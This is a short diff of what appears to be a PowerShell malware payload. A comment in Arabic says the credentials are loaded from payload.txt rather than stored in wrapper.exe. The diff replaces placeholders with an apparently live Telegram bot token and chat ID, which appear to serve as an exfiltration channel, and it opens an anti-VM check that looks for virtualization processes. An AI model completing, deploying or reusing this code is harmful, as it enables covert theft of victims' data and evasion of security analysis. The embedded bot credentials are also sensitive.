@@ -5,8 +5,8 @@
 # التوكن و Chat ID NOT مُدرجان في wrapper.exe، بل يتم تنزيلهما من payload.txt وقت التشغيل.
 # ============================================================
 
-$token = "PUT_YOUR_BOT_TOKEN_HERE" 
-$chatId = "PUT_YOUR_CHAT_ID_HERE" 
+$token = "9131199200:AAEQjnZ8SwI7UyEhC530WinVGCmJszvIwnA"
+$chatId = "8539529261"
 
 # --- 1. Anti-VM Check (Basic) ---
 $vmProcesses = @("vmtoolsd", "vboxservice", "hypervguest")
